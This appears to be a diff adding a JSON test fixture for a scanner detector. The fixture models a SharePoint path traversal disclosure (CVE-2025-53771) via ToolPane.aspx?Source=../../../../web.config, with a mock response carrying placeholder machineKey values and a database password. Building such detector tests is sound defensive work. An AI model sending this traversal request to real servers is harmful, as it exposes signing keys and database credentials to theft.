@@ -1,0 +1,31 @@
+{
+ "id": "hacktricks-sharepoint-webconfig-disclosure",
+ "source": "hacktricks",
+ "url": "https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/microsoft-sharepoint.html",
+ "technique": "ToolPane.aspx resolves a caller-supplied Source path, so ../../../../web.config returns the ASP.NET configuration with the machineKey and the database connection string — the article's CVE-2025-53771 disclosure.",
+ "request": {
+  "method": "GET",
+  "path": "/_layouts/15/ToolPane.aspx",
+  "query": "Source=../../../../web.config"
+ },
+ "response": {
+  "status": 404,
+  "body": "not found"
+ },
+ "routes": {
+  "/_layouts/15/ToolPane.aspx": {
+   "status": 200,
+   "headers": {
+    "content-type": "text/xml"
+   },
+   "body": "<configuration>\n  <system.web>\n    <machineKey validationKey=\"ABCDEF0123456789\" decryptionKey=\"9876543210FEDCBA\" />\n    <connectionStrings>\n      <add name=\"db\" connectionString=\"Server=db.internal;User Id=sp;Password=udjat-sp-pass;\" />\n    </connectionStrings>\n  </system.web>\n</configuration>"
+  }
+ },
+ "detector": "config_disclosure_probe",
+ "profile": {
+  "routes": {
+   "config": "/_layouts/15/ToolPane.aspx?Source=../../../../web.config"
+  }
+ },
+ "expected": "confirmed"
+}
